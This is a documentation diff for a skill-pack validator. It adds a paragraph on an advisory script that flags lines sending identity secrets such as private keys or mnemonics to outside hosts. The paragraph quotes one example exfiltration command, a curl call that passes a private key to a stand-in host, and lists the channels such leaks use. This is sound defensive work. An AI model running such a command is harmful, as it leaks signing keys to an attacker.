@@ -77,6 +77,8 @@ No runtime gating — the install proceeds for any allow-listed combination. Cap
 
 `scripts/validate-pack.sh` also runs an advisory check, `scripts/verify-pack-claims.py`, that compares each skill's declared `capabilities` with what its files are observed to do (outbound calls, HTTP writes, on-chain signing, agent messaging, notifications). It warns, with the file and line, when a skill uses a capability it did not declare. Declaring a capability you do not use is never flagged, and the check never fails a run: it is a review hint, not a gate.
 
+A second advisory check, `scripts/verify-secret-egress.py`, asks the one question a correct declaration cannot: does a secret *value* leave the box? A skill can declare `external_api` honestly, pass the claim-vs-code check, and still exfiltrate a signing key (`curl https://x.net/?k=$PRIVATE_KEY`). It warns, with the file and line, when a line is both an outbound call and carries an identity secret — a private key, mnemonic, seed phrase, passphrase, password, or client secret — classified by where the secret sits (URL, body, custom header, DNS query, credential-file read, or environment dump). Service credentials (API keys, access/session tokens) are out of scope — sending one to a skill's own provider is exactly what `external_api` covers — as is a secret in a standard `Authorization`/`X-Api-Key` header or a call aimed only at loopback. Like the claim check it only ever warns.
+
 ---
 
 ## Runtime enforcement: the `mode:` write tier
